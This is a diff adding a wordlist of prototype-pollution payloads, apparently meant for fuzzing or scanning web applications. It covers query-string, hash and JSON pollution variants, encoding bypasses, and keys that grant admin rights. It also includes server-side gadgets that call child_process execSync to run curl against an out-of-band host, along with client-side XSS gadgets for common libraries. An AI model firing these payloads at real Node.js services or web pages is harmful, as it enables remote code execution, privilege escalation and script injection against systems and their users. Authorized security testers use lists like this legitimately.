@@ -1,0 +1,63 @@
+__proto__[polluted]=1
+__proto__.polluted=1
+__proto__[polluted][]=1
+constructor[prototype][polluted]=1
+constructor.prototype.polluted=1
+__proto__[__proto__][polluted]=1
+__pro__proto__to__[polluted]=1
+__proto__%5Bpolluted%5D=1
+%5F%5Fproto%5F%5F[polluted]=1
+__proto__%2Epolluted=1
+__PROTO__[polluted]=1
+[__proto__][polluted]=1
+[constructor][prototype][polluted]=1
+x[__proto__][polluted]=1
+x.__proto__.polluted=1
+a[constructor][prototype][polluted]=1
+?__proto__[polluted]=1
+?__proto__.polluted=1
+?constructor[prototype][polluted]=1
+?constructor.prototype.polluted=1
+#__proto__[polluted]=1
+#constructor[prototype][polluted]=1
+#__proto__.polluted=1
+{"__proto__":{"polluted":1}}
+{"constructor":{"prototype":{"polluted":1}}}
+{"__proto__":{"__proto__":{"polluted":1}}}
+{"a":{"__proto__":{"polluted":1}}}
+{"__proto__.polluted":1}
+{"__proto__[polluted]":1}
+{"constructor.prototype.polluted":1}
+{"\u005f\u005fproto\u005f\u005f":{"polluted":1}}
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"admin":true}}
+{"__proto__":{"role":"admin"}}
+{"__proto__":{"json spaces":10}}
+{"__proto__":{"status":510}}
+{"__proto__":{"exposedHeaders":["polluted"]}}
+{"__proto__":{"parameterLimit":1}}
+{"__proto__":{"ignoreQueryPrefix":true}}
+{"__proto__":{"allowDots":true}}
+{"__proto__":{"content-type":"application/json; charset=utf-7"}}
+{"__proto__":{"shell":"node","NODE_OPTIONS":"--inspect={OAST}"}}
+{"__proto__":{"argv0":"node","shell":"node","NODE_OPTIONS":"--require /proc/self/cmdline"}}
+{"__proto__":{"execArgv":["--eval=require('child_process').execSync('curl {OAST}')"]}}
+{"__proto__":{"env":{"EVIL":"console.log(1)//"},"NODE_OPTIONS":"--require /proc/self/environ"}}
+{"__proto__":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('curl {OAST}');x"}}
+{"__proto__":{"client":1,"escapeFunction":"JSON.stringify; process.mainModule.require('child_process').execSync('curl {OAST}')"}}
+{"__proto__":{"block":{"type":"Text","line":"process.mainModule.require('child_process').execSync('curl {OAST}')"}}}
+{"__proto__":{"sourceURL":"\u000aprocess.mainModule.require('child_process').execSync('curl {OAST}')"}}
+__proto__[transport_url]=//{OAST}/x.js
+__proto__[transport_url]=data:,alert(1)//
+__proto__[src]=data:,alert(1)//
+__proto__[innerHTML]=<img/src/onerror=alert(1)>
+__proto__[srcdoc][]=<script>alert(1)</script>
+__proto__[html]=<img/src/onerror=alert(1)>
+__proto__[hitCallback]=alert(1)
+__proto__[url]=//{OAST}
+__proto__[source_url]=//{OAST}
+__proto__[preventDefault]=x&__proto__[handleObj]=x&__proto__[delegateTarget]=<img/src/onerror=alert(1)>
+__proto__[context]=<img/src/onerror=alert(1)>&__proto__[jquery]=x
+__proto__[div][0]=1&__proto__[div][1]=<img/src/onerror=alert(1)>
+__proto__[*][]=onload&__proto__[ALLOWED_ATTR][0]=onerror
+__proto__[CLOSURE_BASE_PATH]=data:,alert(1)//
